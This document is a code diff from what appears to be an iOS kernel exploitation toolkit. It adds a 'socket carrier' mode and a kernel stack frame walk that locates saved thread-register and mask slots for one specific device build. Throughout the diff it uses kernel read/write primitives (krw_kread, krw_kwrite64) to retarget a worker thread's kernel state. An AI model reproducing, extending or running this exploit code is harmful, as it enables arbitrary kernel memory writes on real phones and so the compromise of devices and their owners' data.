@@ -678,18 +678,17 @@ void RCDuoWorkerIOClose(RCDuoWorkerIO *io) {
 }
 
 static BOOL RCIOIsKernelPointer(uint64_t value) {
-    uint64_t normalized = value | kDuoWorkerTagMask;
-    return value != 0 &&
-        (normalized & UINT64_C(0xfffffc0000000000)) ==
-            UINT64_C(0xfffffc0000000000) &&
-        (value & kDuoWorkerVASign) != 0;
+    return RCDuoWorkerIsKernelPointer(value);
 }
 
 static uint64_t RCIOPointerForAccess(uint64_t raw) {
-    if (RCIOIsKernelPointer(raw)) return raw;
-    uint64_t value = raw & kDuoWorkerVAMask;
-    if (value & kDuoWorkerVASign) value |= ~kDuoWorkerVAMask;
-    return (value & ~kDuoWorkerTagMask) | (raw & kDuoWorkerTagMask);
+    return RCDuoWorkerCanonicalizePointer(raw);
+}
+
+static BOOL RCIOSocketCarrierActive(void) {
+    KRWInfo info = krw_info();
+    return info.primitiveReadSize == sizeof(uint64_t) &&
+           info.sourceGuardSize == 0;
 }
 
 static BOOL RCIOWorkerRead64(uint64_t address, uint64_t *value,
@@ -865,14 +864,17 @@ static BOOL RCIOWorkerTROScript(
     BOOL success = NO;
     BOOL readSessionOpen = NO;
     uint32_t failurePhase = 0;
-    status = krw_kread_bulk_session_begin();
-    if (status != KRWStatusOK) {
-        fprintf(stderr,
-            "RC DUO WORKER_IO script_read_session phase=stack begin=%d error=%s\n",
-            status, krw_last_error().UTF8String ?: "unknown");
-        goto release_mutex;
+    BOOL socketCarrier = RCIOSocketCarrierActive();
+    if (!socketCarrier) {
+        status = krw_kread_bulk_session_begin();
+        if (status != KRWStatusOK) {
+            fprintf(stderr,
+                "RC DUO WORKER_IO script_read_session phase=stack begin=%d error=%s\n",
+                status, krw_last_error().UTF8String ?: "unknown");
+            goto release_mutex;
+        }
+        readSessionOpen = YES;
     }
-    readSessionOpen = YES;
     for (unsigned attempt = 1; attempt <= 3; ++attempt) {
         result.phase = 2;
         if (RCIOWorkerRead64(plan.helperThread +
@@ -891,30 +893,68 @@ static BOOL RCIOWorkerTROScript(
         usleep(50000);
     }
     if (!RCIOIsKernelPointer(result.kernelSP)) goto release_mutex;
-    result.troSlot = result.kernelSP + kDuoWorkerTROStackSlot;
-    maskSlot = result.kernelSP + kDuoWorkerTROMaskSlot;
-    result.phase = 3;
-    if (!RCIOWorkerRead64(result.troSlot, &result.savedTro,
-                          "saved-tro") ||
-        !RCIOWorkerRead64(maskSlot, &result.savedMask,
-                          "saved-mask") ||
-        result.savedTro != plan.dummyTro ||
-        result.savedMask != plan.masks) {
-        fprintf(stderr,
-            "RC DUO WORKER_IO script_signature=FAIL tro=0x%016llx mask=0x%016llx expected_tro=0x%016llx expected_mask=0x%016llx\n",
-            result.savedTro, result.savedMask, plan.dummyTro, plan.masks);
-        goto release_mutex;
+    if (KRWDuoRemoteCallCurrentTarget() ==
+        KRWDuoRemoteCallTarget24B156Phone14_5) {
+        uint64_t fpRaw = 0;
+        if (RCIOWorkerRead64(kstack + 0x50, &fpRaw, "saved-fp")) {
+            uint64_t fp = RCIOPointerForAccess(fpRaw);
+            for (int f = 0; f < 16 && RCIOIsKernelPointer(fp); ++f) {
+                uint64_t prevRaw = 0;
+                uint64_t candTro = 0;
+                if (!RCIOWorkerRead64(fp, &prevRaw, "frame-prev")) break;
+                uint64_t prevFP = RCIOPointerForAccess(prevRaw);
+                if (RCIOWorkerRead64(fp - 0x48, &candTro, "frame-x27") &&
+                    candTro == plan.dummyTro &&
+                    RCIOIsKernelPointer(prevFP)) {
+                    uint64_t candMask = 0;
+                    if (RCIOWorkerRead64(prevFP - 0x38, &candMask, "frame-mask") &&
+                        candMask == plan.masks) {
+                        result.troSlot = fp - 0x48;
+                        maskSlot = prevFP - 0x38;
+                        result.savedTro = candTro;
+                        result.savedMask = candMask;
+                        break;
+                    }
+                }
+                fp = prevFP;
+            }
+        }
+        result.phase = 3;
+        if (result.savedTro != plan.dummyTro ||
+            result.savedMask != plan.masks) {
+            fprintf(stderr,
+                "RC DUO WORKER_IO script_signature=FAIL tro=0x%016llx mask=0x%016llx expected_tro=0x%016llx expected_mask=0x%016llx\n",
+                result.savedTro, result.savedMask, plan.dummyTro, plan.masks);
+            goto release_mutex;
+        }
+    } else {
+        result.troSlot = result.kernelSP + kDuoWorkerTROStackSlot;
+        maskSlot = result.kernelSP + kDuoWorkerTROMaskSlot;
+        result.phase = 3;
+        if (!RCIOWorkerRead64(result.troSlot, &result.savedTro,
+                              "saved-tro") ||
+            !RCIOWorkerRead64(maskSlot, &result.savedMask,
+                              "saved-mask") ||
+            result.savedTro != plan.dummyTro ||
+            result.savedMask != plan.masks) {
+            fprintf(stderr,
+                "RC DUO WORKER_IO script_signature=FAIL tro=0x%016llx mask=0x%016llx expected_tro=0x%016llx expected_mask=0x%016llx\n",
+                result.savedTro, result.savedMask, plan.dummyTro, plan.masks);
+            goto release_mutex;
+        }
     }
     fprintf(stderr,
         "RC DUO WORKER_IO script_signature=PASS sp=0x%016llx slot=0x%016llx\n",
         result.kernelSP, result.troSlot);
-    status = krw_kread_bulk_session_end();
-    readSessionOpen = NO;
-    if (status != KRWStatusOK) {
-        fprintf(stderr,
-            "RC DUO WORKER_IO script_read_session phase=stack end=%d error=%s\n",
-            status, krw_last_error().UTF8String ?: "unknown");
-        goto release_mutex;
+    if (readSessionOpen) {
+        status = krw_kread_bulk_session_end();
+        readSessionOpen = NO;
+        if (status != KRWStatusOK) {
+            fprintf(stderr,
+                "RC DUO WORKER_IO script_read_session phase=stack end=%d error=%s\n",
+                status, krw_last_error().UTF8String ?: "unknown");
+            goto release_mutex;
+        }
     }
     result.phase = 4;
     result.flags |= RCDuoTROResultRetargetAttempted;
@@ -941,7 +981,7 @@ static BOOL RCIOWorkerTROScript(
     if (status != KRWStatusOK) goto complete;
     result.flags |= RCDuoTROResultOwnerless;
     result.phase = 7;
-    status = krw_transport_quiesce(180000);
+    status = socketCarrier ? KRWStatusOK : krw_transport_quiesce(180000);
     fprintf(stderr,
         "RC DUO WORKER_IO script_quiesce status=%d\n", status);
     if (status == KRWStatusOK) result.flags |= RCDuoTROResultQuiesced;
@@ -961,7 +1001,7 @@ release_mutex:
     if (!(result.flags & RCDuoTROResultRetargeted))
         failurePhase = result.phase;
     result.phase = 5;
-    if (!readSessionOpen) {
+    if (!readSessionOpen && !socketCarrier) {
         status = krw_kread_bulk_session_begin();
         if (status == KRWStatusOK) {
             readSessionOpen = YES;
@@ -1030,7 +1070,7 @@ release_mutex:
     }
     result.flags |= RCDuoTROResultOwnerless;
     result.phase = 7;
-    status = krw_transport_quiesce(180000);
+    status = socketCarrier ? KRWStatusOK : krw_transport_quiesce(180000);
     fprintf(stderr,
         "RC DUO WORKER_IO script_quiesce status=%d\n", status);
     if (status == KRWStatusOK) result.flags |= RCDuoTROResultQuiesced;
@@ -1265,7 +1305,7 @@ void RCDuoWorkerIOServer(void) {
             case RCDuoWorkerOpWrite64:
                 if (request.length == 0 && (request.address & 7) == 0) {
                     usedCarrier = YES;
-                    reply.status = bulkSessionActive ?
+                    reply.status = (bulkSessionActive && !RCIOSocketCarrierActive()) ?
                         krw_kwrite64_observed(request.address,
                                               request.value) :
                         krw_kwrite64_exact(request.address,
@@ -1281,18 +1321,21 @@ void RCDuoWorkerIOServer(void) {
                 break;
             case RCDuoWorkerOpQuiesce:
                 if (!request.address && !request.value && !request.length)
-                    reply.status = krw_transport_quiesce(180000);
+                    reply.status = RCIOSocketCarrierActive() ?
+                        KRWStatusOK : krw_transport_quiesce(180000);
                 break;
             case RCDuoWorkerOpReadSessionBegin:
                 if (!request.address && !request.value && !request.length) {
-                    reply.status = krw_kread_bulk_session_begin();
+                    reply.status = RCIOSocketCarrierActive() ?
+                        KRWStatusOK : krw_kread_bulk_session_begin();
                     if (reply.status == KRWStatusOK)
                         bulkSessionActive = YES;
                 }
                 break;
             case RCDuoWorkerOpReadSessionEnd:
                 if (!request.address && !request.value && !request.length) {
-                    reply.status = krw_kread_bulk_session_end();
+                    reply.status = RCIOSocketCarrierActive() ?
+                        KRWStatusOK : krw_kread_bulk_session_end();
                     if (reply.status == KRWStatusOK)
                         bulkSessionActive = NO;
                 }
